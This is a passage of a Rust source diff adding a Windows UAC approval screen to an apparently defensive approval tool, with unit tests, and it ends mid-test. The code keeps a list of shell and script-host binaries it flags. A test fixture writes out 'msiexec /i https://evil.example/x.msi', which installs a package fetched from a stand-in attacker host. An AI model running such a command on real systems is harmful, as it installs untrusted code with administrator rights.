@@ -2,7 +2,11 @@
 
 use std::borrow::Cow;
 
-use oshioki_protocol::{AuthInvocationV1, AuthRequestV1, RequestV1, escape_for_terminal};
+use oshioki_protocol::{
+    AuthInvocationV1, AuthRequestV1, ObservedUacTargetV1, RequestV1, UacBinaryInfoV1,
+    UacRequestKindV1, UacRequestV1, UacSignatureStatusV1, UacTargetV1, UacTrustStateV1,
+    escape_for_terminal,
+};
 
 /// Names the account that invoked sudo. The numeric UID is always shown: the
 /// name is a host-side lookup that can fail, and the number is what PAM
@@ -234,6 +238,267 @@ impl DisplayCopy {
 
 const HIDDEN_DETAIL: (Cow<'static, str>, String) = (Cow::Borrowed(""), String::new());
 
+/// Known Windows interactive shells and script hosts that confer broad
+/// administrator execution power regardless of the host's classification flag.
+const WINDOWS_SHELL_BASENAMES: &[&str] = &[
+    "cmd.exe",
+    "powershell.exe",
+    "pwsh.exe",
+    "wscript.exe",
+    "cscript.exe",
+    "mshta.exe",
+    "rundll32.exe",
+    "regsvr32.exe",
+    "wt.exe",
+    "bash.exe",
+    "wsl.exe",
+];
+
+/// Extracts the file basename from a Windows or Unix path.
+pub fn windows_path_basename(path: &str) -> &str {
+    path.rsplit(['\\', '/'])
+        .find(|part| !part.is_empty())
+        .unwrap_or(path)
+}
+
+/// Whether a Windows UAC target launches an interactive shell or script host.
+pub fn is_uac_shell_or_interpreter(target: &UacTargetV1) -> bool {
+    if target.is_shell_or_interpreter {
+        return true;
+    }
+    let candidates = [
+        target.binary.as_ref().map(|b| b.path.as_str()),
+        match &target.request_kind {
+            UacRequestKindV1::Exe {
+                application_name, ..
+            } => Some(application_name.as_str()),
+            UacRequestKindV1::Com { server_binary, .. } => server_binary.as_deref(),
+            UacRequestKindV1::PackagedApp {
+                application_name, ..
+            } => application_name.as_deref(),
+            UacRequestKindV1::Msi { .. } | UacRequestKindV1::ActiveX { .. } => None,
+        },
+    ];
+    candidates.into_iter().flatten().any(|path| {
+        let base = windows_path_basename(path);
+        WINDOWS_SHELL_BASENAMES
+            .iter()
+            .any(|shell| base.eq_ignore_ascii_case(shell))
+    })
+}
+
+fn is_msiexec_binary(binary: &UacBinaryInfoV1) -> bool {
+    windows_path_basename(&binary.path).eq_ignore_ascii_case("msiexec.exe")
+}
+
+/// Whether a UAC `Exe` request launches `msiexec.exe`.
+pub fn is_uac_msiexec_exe(target: &UacTargetV1) -> bool {
+    let UacRequestKindV1::Exe {
+        application_name, ..
+    } = &target.request_kind
+    else {
+        return false;
+    };
+    windows_path_basename(application_name).eq_ignore_ascii_case("msiexec.exe")
+        || target.binary.as_ref().is_some_and(is_msiexec_binary)
+}
+
+/// Whether an `Exe` installer command line (for `msiexec.exe` or when an
+/// `msi_package` is present) references MSI transforms (`TRANSFORMS=`, `.mst`)
+/// or patches (`PATCH=`, `.msp`), which can inject unsigned behavior alongside
+/// a signed `.msi` package.
+pub fn has_msi_transforms_or_patches(target: &UacTargetV1) -> bool {
+    let UacRequestKindV1::Exe {
+        command_line: Some(cmdline),
+        ..
+    } = &target.request_kind
+    else {
+        return false;
+    };
+    if !is_uac_msiexec_exe(target) && target.msi_package.is_none() {
+        return false;
+    }
+    let lower = cmdline.to_ascii_lowercase();
+    lower.contains("transforms=")
+        || lower.contains("patch=")
+        || lower.contains(".mst")
+        || lower.contains(".msp")
+}
+
+fn uac_primary_binary(target: &UacTargetV1) -> Option<&UacBinaryInfoV1> {
+    if let Some(pkg) = target.msi_package.as_ref() {
+        Some(pkg)
+    } else if is_uac_msiexec_exe(target)
+        || (matches!(target.request_kind, UacRequestKindV1::Msi { .. })
+            && target.binary.as_ref().is_some_and(is_msiexec_binary))
+    {
+        // Never let `msiexec.exe`'s Microsoft signature mask an uninspected `.msi`.
+        None
+    } else {
+        target.binary.as_ref()
+    }
+}
+
+/// Effective signature status of the primary payload for a Windows UAC target.
+pub fn uac_effective_signature(target: &UacTargetV1) -> &UacSignatureStatusV1 {
+    uac_primary_binary(target).map_or(&UacSignatureStatusV1::Unavailable, |binary| {
+        &binary.signature
+    })
+}
+
+/// Human-readable label for a Windows UAC trust state.
+pub fn uac_trust_state_label(state: UacTrustStateV1) -> &'static str {
+    match state {
+        UacTrustStateV1::Trusted => "Trusted",
+        UacTrustStateV1::Untrusted => "Untrusted",
+        UacTrustStateV1::Blocked => "Blocked",
+        UacTrustStateV1::Unknown => "Unknown",
+    }
+}
+
+/// Unescaped human-readable publisher label for a Windows UAC request.
+pub fn uac_publisher_label(observed: &ObservedUacTargetV1) -> String {
+    let ObservedUacTargetV1::Available(target) = observed else {
+        return "Unavailable".to_owned();
+    };
+    match uac_effective_signature(target) {
+        UacSignatureStatusV1::Verified { publisher, .. } => {
+            return format!("Verified: {publisher}");
+        }
+        UacSignatureStatusV1::Unsigned => return "Unsigned".to_owned(),
+        UacSignatureStatusV1::Invalid { .. } => return "Invalid signature".to_owned(),
+        UacSignatureStatusV1::Unavailable => {}
+    }
+    if let UacRequestKindV1::Msi {
+        publisher: Some(publisher),
+        ..
+    } = &target.request_kind
+        && !publisher.is_empty()
+    {
+        return format!("Unverified claim: {publisher}");
+    }
+    "Unavailable".to_owned()
+}
+
+fn uac_binary_display_name(binary: Option<&UacBinaryInfoV1>) -> Option<&str> {
+    binary.and_then(|b| {
+        b.product_name
+            .as_deref()
+            .filter(|s| !s.is_empty())
+            .or_else(|| b.file_description.as_deref().filter(|s| !s.is_empty()))
+    })
+}
+
+/// Unescaped human-readable application name for a Windows UAC request.
+pub fn uac_application_label(observed: &ObservedUacTargetV1) -> String {
+    let ObservedUacTargetV1::Available(target) = observed else {
+        return "Unavailable".to_owned();
+    };
+    match &target.request_kind {
+        UacRequestKindV1::Exe {
+            application_name, ..
+        } => {
+            if let Some(pkg) = target.msi_package.as_ref() {
+                uac_binary_display_name(Some(pkg)).map_or_else(
+                    || windows_path_basename(&pkg.path).to_owned(),
+                    str::to_owned,
+                )
+            } else {
+                uac_binary_display_name(target.binary.as_ref()).map_or_else(
+                    || windows_path_basename(application_name).to_owned(),
+                    str::to_owned,
+                )
+            }
+        }
+        UacRequestKindV1::Msi {
+            product_name,
+            package_name,
+            path,
+            ..
+        } => product_name
+            .as_deref()
+            .filter(|s| !s.is_empty())
+            .or_else(|| package_name.as_deref().filter(|s| !s.is_empty()))
+            .or_else(|| uac_binary_display_name(target.msi_package.as_ref()))
+            .or_else(|| path.as_deref().map(windows_path_basename))
+            .or_else(|| {
+                target
+                    .msi_package
+                    .as_ref()
+                    .map(|b| windows_path_basename(&b.path))
+            })
+            .unwrap_or("MSI installer")
+            .to_owned(),
+        UacRequestKindV1::Com {
+            clsid,
+            friendly_name,
+            server_binary,
+            ..
+        } => friendly_name
+            .as_deref()
+            .filter(|s| !s.is_empty())
+            .or_else(|| uac_binary_display_name(target.binary.as_ref()))
+            .or_else(|| server_binary.as_deref().map(windows_path_basename))
+            .unwrap_or(clsid.as_str())
+            .to_owned(),
+        UacRequestKindV1::ActiveX {
+            local_install_source,
+        } => uac_binary_display_name(target.binary.as_ref())
+            .or_else(|| local_install_source.as_deref().map(windows_path_basename))
+            .unwrap_or("ActiveX control")
+            .to_owned(),
+        UacRequestKindV1::PackagedApp {
+            application_name,
+            package_family_name,
+            ..
+        } => application_name
+            .as_deref()
+            .filter(|s| !s.is_empty())
+            .or_else(|| uac_binary_display_name(target.binary.as_ref()))
+            .or_else(|| package_family_name.as_deref().filter(|s| !s.is_empty()))
+            .unwrap_or("Packaged app")
+            .to_owned(),
+    }
+}
+
+/// Unescaped origin label for a Windows UAC request.
+pub fn uac_origin_label(observed: &ObservedUacTargetV1) -> &'static str {
+    let ObservedUacTargetV1::Available(target) = observed else {
+        return "Unavailable";
+    };
+    let zone = uac_primary_binary(target).and_then(|b| b.zone_id);
+    match zone {
+        Some(0) => "Local (Zone 0)",
+        Some(1) => "Local intranet (Zone 1)",
+        Some(2) => "Trusted sites (Zone 2)",
+        Some(3) => "Internet (Zone 3)",
+        Some(4) => "Restricted sites (Zone 4)",
+        Some(_) => "External / unknown zone",
+        None => {
+            if is_uac_msiexec_exe(target) && target.msi_package.is_none() {
+                "Unavailable"
+            } else {
+                match &target.request_kind {
+                    UacRequestKindV1::Com { .. } => "COM elevation",
+                    UacRequestKindV1::Msi { .. } => "MSI installer",
+                    UacRequestKindV1::ActiveX { .. } => "ActiveX installer",
+                    UacRequestKindV1::PackagedApp { .. } => "Packaged app",
+                    UacRequestKindV1::Exe { .. } => "Local (no Internet mark)",
+                }
+            }
+        }
+    }
+}
+
+/// Visual mode for the approval window.
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq)]
+pub enum PromptKind {
+    #[default]
+    Command,
+    FileEdit,
+    WindowsUac,
+}
+
 /// Complete visible copy for one approval. Details carry independent labels
 /// and values. Do not add Debug or use these strings in diagnostics.
 pub struct ApprovalView {
@@ -245,7 +510,7 @@ pub struct ApprovalView {
     pub environment_label: String,
     pub environment: String,
     pub signature_scope: Cow<'static, str>,
-    pub is_file_edit: bool,
+    pub prompt_kind: PromptKind,
     /// Untrusted agent-supplied reason (`OSHIOKI_REASON`), escaped for display.
     pub agent_reason: String,
     /// Safety filter strip tone: `""`, `"checking"`, `"ok"`, or `"warn"`.
@@ -355,7 +620,7 @@ impl ApprovalView {
             environment_label,
             environment,
             signature_scope: Cow::Borrowed("Signs only this command."),
-            is_file_edit: false,
+            prompt_kind: PromptKind::Command,
             agent_reason,
             filter_tone: String::new(),
             filter_title: String::new(),
@@ -461,7 +726,7 @@ impl ApprovalView {
             environment_label,
             environment,
             signature_scope,
-            is_file_edit: true,
+            prompt_kind: PromptKind::FileEdit,
             agent_reason,
             filter_tone: String::new(),
             filter_title: String::new(),
@@ -537,8 +802,336 @@ impl ApprovalView {
             environment_label: String::new(),
             environment: String::new(),
             signature_scope: Cow::Borrowed("Authenticates only this sudo session."),
-            is_file_edit: false,
+            prompt_kind: PromptKind::Command,
             agent_reason,
+            filter_tone: String::new(),
+            filter_title: String::new(),
+            filter_summary: String::new(),
+            filter_signals: String::new(),
+            opener_label: String::new(),
+        }
+    }
+
+    #[allow(clippy::too_many_lines)]
+    pub fn windows_uac(request: &UacRequestV1) -> Self {
+        let trusted = &request.trusted;
+        let mut display = DisplayCopy::default();
+        let (title, host) = display.title_and_host("Approve Windows UAC", &trusted.host);
+
+        let mut warnings: Vec<&'static str> = Vec::new();
+        let mut pane_lines: Vec<String> = Vec::new();
+
+        match &request.observed {
+            ObservedUacTargetV1::Unavailable { reason } => {
+                warnings.push(
+                    "Windows did not report the target application — approve only if you initiated this UAC prompt",
+                );
+                pane_lines.push("Unavailable".to_owned());
+                if let Some(reason) = reason {
+                    pane_lines.push(format!("Reason: {}", display.text(reason)));
+                }
+            }
+            ObservedUacTargetV1::Available(target) => {
+                if is_uac_shell_or_interpreter(target) {
+                    warnings.push(
+                        "Interactive shell or script host — grants full administrator control",
+                    );
+                }
+                let uninspected_msiexec =
+                    is_uac_msiexec_exe(target) && target.msi_package.is_none();
+                if uninspected_msiexec {
+                    warnings.push(
+                        "Installer package could not be inspected — verify the command line below",
+                    );
+                }
+                if has_msi_transforms_or_patches(target) {
+                    warnings.push(
+                        "Installer command specifies transforms or patches — verify the full command line below",
+                    );
+                }
+                let is_msi_payload = target.msi_package.is_some()
+                    || matches!(target.request_kind, UacRequestKindV1::Msi { .. });
+                let effective_sig = uac_effective_signature(target);
+                match effective_sig {
+                    UacSignatureStatusV1::Unsigned => {
+                        warnings.push(if is_msi_payload {
+                            "Unsigned MSI installer — verify source before approving"
+                        } else {
+                            "Unsigned application — verify source before approving"
+                        });
+                    }
+                    UacSignatureStatusV1::Invalid { .. } => {
+                        warnings.push(if is_msi_payload {
+                            "Invalid MSI installer signature — verify source before approving"
+                        } else {
+                            "Invalid digital signature — verify source before approving"
+                        });
+                    }
+                    UacSignatureStatusV1::Unavailable => {
+                        warnings.push(
+                            "Digital signature could not be verified — verify source before approving",
+                        );
+                    }
+                    UacSignatureStatusV1::Verified { .. } => {
+                        if target.msi_package.is_some()
+                            && let Some(binary) = &target.binary
+                        {
+                            match &binary.signature {
+                                UacSignatureStatusV1::Unsigned => {
+                                    warnings.push(
+                                        "Unsigned application — verify source before approving",
+                                    );
+                                }
+                                UacSignatureStatusV1::Invalid { .. } => {
+                                    warnings.push(
+                                        "Invalid digital signature — verify source before approving",
+                                    );
+                                }
+                                UacSignatureStatusV1::Verified { .. }
+                                | UacSignatureStatusV1::Unavailable => {}
+                            }
+                        }
+                    }
+                }
+                match target.trust_state {
+                    UacTrustStateV1::Trusted => {}
+                    UacTrustStateV1::Untrusted => {
+                        warnings.push("Windows marked this UAC prompt untrusted");
+                    }
+                    UacTrustStateV1::Blocked => {
+                        warnings.push("Windows marked this UAC prompt blocked");
+                    }
+                    UacTrustStateV1::Unknown => {
+                        warnings.push("Windows UAC trust state is unknown");
+                    }
+                }
+                let is_internet = target
+                    .binary
+                    .as_ref()
+                    .and_then(|b| b.zone_id)
+                    .is_some_and(|z| z >= 3)
+                    || target
+                        .msi_package
+                        .as_ref()
+                        .and_then(|b| b.zone_id)
+                        .is_some_and(|z| z >= 3);
+                if is_internet {
+                    warnings.push("Downloaded from the Internet — verify the source URL below");
+                }
+
+                match &target.request_kind {
+                    UacRequestKindV1::Exe {
+                        application_name,
+                        command_line,
+                        dll_param,
+                    } => {
+                        pane_lines.push(format!("Executable: {}", display.text(application_name)));
+                        if let Some(command_line) = command_line {
+                            pane_lines
+                                .push(format!("Command line: {}", display.text(command_line)));
+                        }
+                        if let Some(dll_param) = dll_param {
+                            pane_lines.push(format!("DLL parameter: {}", display.text(dll_param)));
+                        }
+                    }
+                    UacRequestKindV1::Msi {
+                        action,
+                        package_name,
+                        product_name,
+                        publisher,
+                        version,
+                        path,
+                    } => {
+                        let primary = path
+                            .as_deref()
+                            .or(package_name.as_deref())
+                            .or(product_name.as_deref())
+                            .unwrap_or("MSI installer");
+                        pane_lines.push(display.text(primary));
+                        if let Some(product_name) = product_name {
+                            let mut line = format!("Product: {}", display.text(product_name));
+                            if let Some(version) = version {
+                                line.push_str(" (");
+                                line.push_str(&display.text(version));
+                                line.push(')');
+                            }
+                            pane_lines.push(line);
+                        }
+                        if let Some(action) = action {
+                            pane_lines.push(format!("MSI action: {}", display.text(action)));
+                        }
+                        if let Some(publisher) = publisher {
+                            if matches!(effective_sig, UacSignatureStatusV1::Verified { .. }) {
+                                pane_lines
+                                    .push(format!("MSI publisher: {}", display.text(publisher)));
+                            } else {
+                                pane_lines.push(format!(
+                                    "MSI publisher: Unverified claim: {}",
+                                    display.text(publisher)
+                                ));
+                            }
+                        }
+                    }
+                    UacRequestKindV1::Com {
+                        clsid,
+                        friendly_name,
+                        server_binary,
+                        requestor,
+                    } => {
+                        pane_lines.push(format!("COM CLSID {}", display.text(clsid)));
+                        if let Some(friendly_name) = friendly_name {
+                            pane_lines.push(format!("Object: {}", display.text(friendly_name)));
+                        }
+                        if let Some(server_binary) = server_binary {
+                            pane_lines
+                                .push(format!("Server binary: {}", display.text(server_binary)));
+                        }
+                        if let Some(requestor) = requestor {
+                            pane_lines.push(format!("Requestor: {}", display.text(requestor)));
+                        }
+                    }
+                    UacRequestKindV1::ActiveX {
+                        local_install_source,
+                    } => {
+                        pane_lines.push("ActiveX control installation".to_owned());
+                        if let Some(source) = local_install_source {
+                            pane_lines.push(format!("Install source: {}", display.text(source)));
+                        }
+                    }
+                    UacRequestKindV1::PackagedApp {
+                        application_name,
+                        command_line,
+                        package_family_name,
+                        application_id,
+                    } => {
+                        if let Some(application_name) = application_name {
+                            pane_lines
+                                .push(format!("Executable: {}", display.text(application_name)));
+                        } else if command_line.is_none() && package_family_name.is_none() {
+                            pane_lines.push("Packaged app".to_owned());
+                        }
+                        if let Some(command_line) = command_line {
+                            pane_lines
+                                .push(format!("Command line: {}", display.text(command_line)));
+                        }
+                        if let Some(family) = package_family_name {
+                            pane_lines.push(format!("Package: {}", display.text(family)));
+                        }
+                        if let Some(app_id) = application_id {
+                            pane_lines.push(format!("Application ID: {}", display.text(app_id)));
+                        }
+                    }
+                }
+
+                pane_lines.push(format!(
+                    "UAC trust state: {}",
+                    uac_trust_state_label(target.trust_state)
+                ));
+
+                if let Some(binary) = &target.binary {
+                    if let UacSignatureStatusV1::Invalid { reason } = &binary.signature {
+                        pane_lines.push(format!("Signature error: {}", display.text(reason)));
+                    }
+                    if let Some(sha256) = &binary.sha256 {
+                        pane_lines.push(format!("SHA-256: {}", display.text(sha256)));
+                    }
+                    if let Some(host_url) = &binary.host_url {
+                        pane_lines.push(format!("Download URL: {}", display.text(host_url)));
+                    }
+                    if let Some(referrer_url) = &binary.referrer_url {
+                        pane_lines.push(format!("Referrer URL: {}", display.text(referrer_url)));
+                    }
+                }
+
+                if !target.caller_chain.is_empty() {
+                    let chain = target
+                        .caller_chain
+                        .iter()
+                        .map(|entry| {
+                            format!(
+                                "{} ({})",
+                                display.text(windows_path_basename(&entry.image)),
+                                entry.pid
+                            )
+                        })
+                        .collect::<Vec<_>>()
+                        .join("  →  ");
+                    pane_lines.push(format!("Caller chain: {chain}"));
+                }
+
+                if let Some(msi) = &target.msi_package {
+                    let sig = match &msi.signature {
+                        UacSignatureStatusV1::Verified { publisher, .. } => {
+                            format!("Verified: {}", display.text(publisher))
+                        }
+                        UacSignatureStatusV1::Unsigned => "Unsigned".to_owned(),
+                        UacSignatureStatusV1::Invalid { reason } => {
+                            format!("Invalid ({})", display.text(reason))
+                        }
+                        UacSignatureStatusV1::Unavailable => "Unavailable".to_owned(),
+                    };
+                    pane_lines.push(format!("MSI package: {} ({sig})", display.text(&msi.path)));
+                    if let Some(sha256) = &msi.sha256 {
+                        pane_lines.push(format!("MSI SHA-256: {}", display.text(sha256)));
+                    }
+                    if let Some(host_url) = &msi.host_url {
+                        pane_lines.push(format!("MSI Download URL: {}", display.text(host_url)));
+                    }
+                    if let Some(referrer_url) = &msi.referrer_url {
+                        pane_lines
+                            .push(format!("MSI Referrer URL: {}", display.text(referrer_url)));
+                    }
+                }
+            }
+        }
+
+        let requested_by = match (&trusted.requesting_user, &trusted.requesting_sid) {
+            (Some(user), Some(sid)) => {
+                format!("{} ({})", display.text(user), display.text(sid))
+            }
+            (Some(user), None) => display.text(user),
+            (None, Some(sid)) => {
+                format!("Session {} ({})", trusted.session_id, display.text(sid))
+            }
+            (None, None) => format!("Session {}", trusted.session_id),
+        };
+        let elevates_as = format!(
+            "{} (Administrator)",
+            display.text(&trusted.target_admin_account)
+        );
+        let publisher = display.text(&uac_publisher_label(&request.observed));
+        let application = display.text(&uac_application_label(&request.observed));
+        let origin = uac_origin_label(&request.observed).to_owned();
+        let prompt = if trusted.secure_desktop {
+            "Secure desktop".to_owned()
+        } else {
+            "Standard desktop".to_owned()
+        };
+
+        let details = [
+            host,
+            (Cow::Borrowed("Requested by"), requested_by),
+            (Cow::Borrowed("Elevates as"), elevates_as),
+            (Cow::Borrowed("Publisher"), publisher),
+            (Cow::Borrowed("Application"), application),
+            (Cow::Borrowed("Origin"), origin),
+            (Cow::Borrowed("Prompt"), prompt),
+        ];
+
+        let base_warning = warnings.join(". ");
+        Self {
+            title,
+            command_label: "Observed UAC target (context only)".into(),
+            command: pane_lines.join("\n"),
+            warning: display.warning(&base_warning),
+            details,
+            environment_label: String::new(),
+            environment: String::new(),
+            signature_scope: Cow::Borrowed(
+                "Authenticates this Windows UAC prompt as an administrator. Windows AppInfo launches the program.",
+            ),
+            prompt_kind: PromptKind::WindowsUac,
+            agent_reason: String::new(),
             filter_tone: String::new(),
             filter_title: String::new(),
             filter_summary: String::new(),
@@ -649,7 +1242,11 @@ impl From<ApprovalView> for oshioki_enclave::ReviewText {
             environment_label: view.environment_label,
             environment: view.environment,
             signature_scope: view.signature_scope,
-            is_file_edit: view.is_file_edit,
+            prompt_kind: match view.prompt_kind {
+                PromptKind::Command => oshioki_enclave::PromptKind::Command,
+                PromptKind::FileEdit => oshioki_enclave::PromptKind::FileEdit,
+                PromptKind::WindowsUac => oshioki_enclave::PromptKind::WindowsUac,
+            },
             agent_reason: view.agent_reason,
             filter_tone: view.filter_tone,
             filter_title: view.filter_title,
@@ -899,5 +1496,531 @@ mod tests {
         let (_, _, jev_summary, jev_signals) = super::format_filter_strip(&warn_jev);
         assert_eq!(jev_summary, "Restarts nginx.");
         assert_eq!(jev_signals, "Risk: caution");
+    }
+
+    #[test]
+    #[allow(clippy::too_many_lines)]
+    fn windows_uac_view_formats_warnings_backslashes_and_details() {
+        use oshioki_protocol::{
+            ObservedUacTargetV1, TrustedUacContextV1, UAC_REQUEST_TYPE, UAC_WIRE_VERSION,
+            UacBinaryInfoV1, UacProcessEntryV1, UacRequestKindV1, UacRequestV1,
+            UacSignatureStatusV1, UacTargetV1, UacTrustStateV1, encode_base64url,
+        };
+
+        let mut request = UacRequestV1 {
+            version: UAC_WIRE_VERSION,
+            request_type: UAC_REQUEST_TYPE.into(),
+            request_id: "uac-test-1".into(),
+            nonce: encode_base64url(&[3; 16]),
+            trusted: TrustedUacContextV1 {
+                host: "workstation-01".into(),
+                session_id: 1,
+                requesting_user: Some(r"WORKSTATION-01\alex".into()),
+                requesting_sid: Some("S-1-5-21-0-0-0-1001".into()),
+                target_admin_account: r"WORKSTATION-01\oshioki-admin".into(),
+                secure_desktop: true,
+            },
+            observed: ObservedUacTargetV1::Available(UacTargetV1 {
+                request_kind: UacRequestKindV1::Exe {
+                    application_name: r"C:\Users\alex\Downloads\setup.exe".into(),
+                    command_line: Some(r#""C:\Users\alex\Downloads\setup.exe" /quiet"#.into()),
+                    dll_param: None,
+                },
+                trust_state: UacTrustStateV1::Untrusted,
+                binary: Some(UacBinaryInfoV1 {
+                    path: r"C:\Users\alex\Downloads\setup.exe".into(),
+                    sha256: Some("a".repeat(64)),
+                    signature: UacSignatureStatusV1::Unsigned,
+                    product_name: Some("Example Setup".into()),
+                    file_description: None,
+                    company_name: None,
+                    file_version: None,
+                    zone_id: Some(3),
+                    host_url: Some("https://downloads.example/setup.exe".into()),
+                    referrer_url: None,
+                }),
+                msi_package: None,
+                caller_pid: Some(4200),
+                caller_chain: vec![UacProcessEntryV1 {
+                    pid: 4200,
+                    image: r"C:\Windows\explorer.exe".into(),
+                }],
+                is_shell_or_interpreter: false,
+            }),
+            issued_at: 1000,
+            expires_at: 1090,
+        };
+        let view = ApprovalView::windows_uac(&request);
+        assert_eq!(view.prompt_kind, super::PromptKind::WindowsUac);
+        assert_eq!(view.title, "Approve Windows UAC on workstation-01");
+        assert!(
+            view.warning
+                .contains("Unsigned application — verify source before approving")
+        );
+        assert!(
+            view.warning
+                .contains("Windows marked this UAC prompt untrusted")
+        );
+        assert!(
+            view.warning
+                .contains("Downloaded from the Internet — verify the source URL below")
+        );
+        assert!(
+            view.command
+                .contains(r"Executable: C:\Users\alex\Downloads\setup.exe")
+        );
+        assert!(
+            view.command
+                .contains(r#"Command line: "C:\Users\alex\Downloads\setup.exe" /quiet"#)
+        );
+        assert!(view.command.contains("UAC trust state: Untrusted"));
+        assert!(
+            view.command
+                .contains("Download URL: https://downloads.example/setup.exe")
+        );
+        assert!(view.command.contains("Caller chain: explorer.exe (4200)"));
+        assert!(view.details.contains(&(
+            "Requested by".into(),
+            r"WORKSTATION-01\alex (S-1-5-21-0-0-0-1001)".into()
+        )));
+        assert!(view.details.contains(&(
+            "Elevates as".into(),
+            r"WORKSTATION-01\oshioki-admin (Administrator)".into()
+        )));
+        assert!(
+            view.details
+                .contains(&("Publisher".into(), "Unsigned".into()))
+        );
+        assert!(
+            view.details
+                .contains(&("Origin".into(), "Internet (Zone 3)".into()))
+        );
+        assert!(
+            view.details
+                .contains(&("Prompt".into(), "Secure desktop".into()))
+        );
+
+        // Basename check catches PowerShell, bash.exe, and wsl.exe even if host flag is false.
+        for shell_path in [
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            r"C:\Windows\System32\bash.exe",
+            r"C:\Windows\System32\wsl.exe",
+        ] {
+            request.observed = ObservedUacTargetV1::Available(UacTargetV1 {
+                request_kind: UacRequestKindV1::Exe {
+                    application_name: shell_path.into(),
+                    command_line: None,
+                    dll_param: None,
+                },
+                trust_state: UacTrustStateV1::Trusted,
+                binary: None,
+                msi_package: None,
+                caller_pid: None,
+                caller_chain: vec![],
+                is_shell_or_interpreter: false,
+            });
+            let shell_view = ApprovalView::windows_uac(&request);
+            assert!(
+                shell_view.warning.contains(
+                    "Interactive shell or script host — grants full administrator control"
+                ),
+                "expected shell warning for {shell_path}: {}",
+                shell_view.warning
+            );
+            assert!(
+                shell_view.warning.contains(
+                    "Digital signature could not be verified — verify source before approving"
+                ),
+                "expected unavailable signature warning for {shell_path}: {}",
+                shell_view.warning
+            );
+            assert!(
+                shell_view
+                    .details
+                    .contains(&("Origin".into(), "Local (no Internet mark)".into())),
+                "expected explicit no-MOTW origin for {shell_path}: {:?}",
+                shell_view.details
+            );
+        }
+
+        // Unavailable target shows warning and session fallback.
+        request.trusted.requesting_user = None;
+        request.trusted.requesting_sid = None;
+        request.observed = ObservedUacTargetV1::Unavailable {
+            reason: Some("consent payload unavailable".into()),
+        };
+        let unavailable_view = ApprovalView::windows_uac(&request);
+        assert!(unavailable_view.warning.contains(
+            "Windows did not report the target application — approve only if you initiated this UAC prompt"
+        ));
+        assert!(
+            unavailable_view
+                .details
+                .contains(&("Requested by".into(), "Session 1".into()))
+        );
+    }
+
+    #[test]
+    #[allow(clippy::too_many_lines)]
+    fn windows_uac_h4_msiexec_unverified_msi_and_trust_state_hardening() {
+        use oshioki_protocol::{
+            ObservedUacTargetV1, TrustedUacContextV1, UAC_REQUEST_TYPE, UAC_WIRE_VERSION,
+            UacBinaryInfoV1, UacRequestKindV1, UacRequestV1, UacSignatureStatusV1, UacTargetV1,
+            UacTrustStateV1, encode_base64url,
+        };
+
+        let base_request = |observed| UacRequestV1 {
+            version: UAC_WIRE_VERSION,
+            request_type: UAC_REQUEST_TYPE.into(),
+            request_id: "uac-h4-1".into(),
+            nonce: encode_base64url(&[9; 16]),
+            trusted: TrustedUacContextV1 {
+                host: "workstation-01".into(),
+                session_id: 1,
+                requesting_user: Some(r"WORKSTATION-01\alex".into()),
+                requesting_sid: None,
+                target_admin_account: r"WORKSTATION-01\oshioki-admin".into(),
+                secure_desktop: true,
+            },
+            observed,
+            issued_at: 1000,
+            expires_at: 1090,
+        };
+
+        let verified_msiexec = UacBinaryInfoV1 {
+            path: r"C:\Windows\System32\msiexec.exe".into(),
+            sha256: None,
+            signature: UacSignatureStatusV1::Verified {
+                publisher: "Microsoft Windows".into(),
+                issuer: Some("Microsoft Windows Production PCA".into()),
+                thumbprint: None,
+            },
+            product_name: Some("Windows® installer".into()),
+            file_description: None,
+            company_name: Some("Microsoft Corporation".into()),
+            file_version: None,
+            zone_id: None,
+            host_url: None,
+            referrer_url: None,
+        };
+
+        // Case 1a: `msiexec /i https://evil.example/x.msi` with `msi_package: None`.
+        let msiexec_none = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Windows\System32\msiexec.exe".into(),
+                command_line: Some(
+                    r"C:\Windows\System32\msiexec.exe /i https://evil.example/x.msi".into(),
+                ),
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: Some(verified_msiexec.clone()),
+            msi_package: None,
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let view_none = ApprovalView::windows_uac(&msiexec_none);
+        assert!(
+            view_none.warning.contains(
+                "Installer package could not be inspected — verify the command line below"
+            ),
+            "{}",
+            view_none.warning
+        );
+        assert!(
+            view_none.warning.contains(
+                "Digital signature could not be verified — verify source before approving"
+            ),
+            "{}",
+            view_none.warning
+        );
+        assert!(
+            view_none
+                .details
+                .contains(&("Publisher".into(), "Unavailable".into())),
+            "msiexec.exe signature must not mask missing msi_package: {:?}",
+            view_none.details
+        );
+        assert!(
+            !view_none
+                .details
+                .iter()
+                .any(|(k, v)| k == "Publisher" && v.contains("Microsoft Windows")),
+            "{:?}",
+            view_none.details
+        );
+        assert!(
+            view_none
+                .command
+                .contains(r"Executable: C:\Windows\System32\msiexec.exe")
+        );
+        assert!(view_none.command.contains(
+            r"Command line: C:\Windows\System32\msiexec.exe /i https://evil.example/x.msi"
+        ));
+
+        // Case 1b: `msiexec /i ...` with `msi_package` signature `Unavailable` and Zone 3.
+        let msiexec_unavail = base_request(ObservedUacTargetV1::Available(UacTargetV1 {
+            request_kind: UacRequestKindV1::Exe {
+                application_name: r"C:\Windows\System32\msiexec.exe".into(),
+                command_line: Some(r"msiexec.exe /i C:\Users\alex\Downloads\evil.msi".into()),
+                dll_param: None,
+            },
+            trust_state: UacTrustStateV1::Trusted,
+            binary: Some(verified_msiexec),
+            msi_package: Some(UacBinaryInfoV1 {
+                path: r"C:\Users\alex\Downloads\evil.msi".into(),
+                sha256: None,
+                signature: UacSignatureStatusV1::Unavailable,
+                product_name: None,
+                file_description: None,
+                company_name: None,
+                file_version: None,
+                zone_id: Some(3),
+                host_url: Some("https://evil.example/x.msi".into()),
+                referrer_url: None,
+            }),
+            caller_pid: None,
+            caller_chain: vec![],
+            is_shell_or_interpreter: false,
+        }));
+        let view_unavail = ApprovalView::windows_uac(&msiexec_unavail);
+        assert!(
+            view_unavail.warning.contains(
+                "Digital signature could not be verified — verify source before approving"
+            ),
+            "{}",
+            view_unavail.warning
+        );
+        assert!(
+            view_unavail
+                .warning
+                .contains("Downloaded from the Internet — verify the source URL below"),
+            "{}",
+            view_unavail.warning
+        );
+        assert!(
+            view_unavail
+                .details
+                .contains(&("Publisher".into(), "Unavailable".into())),
+            "{:?}",
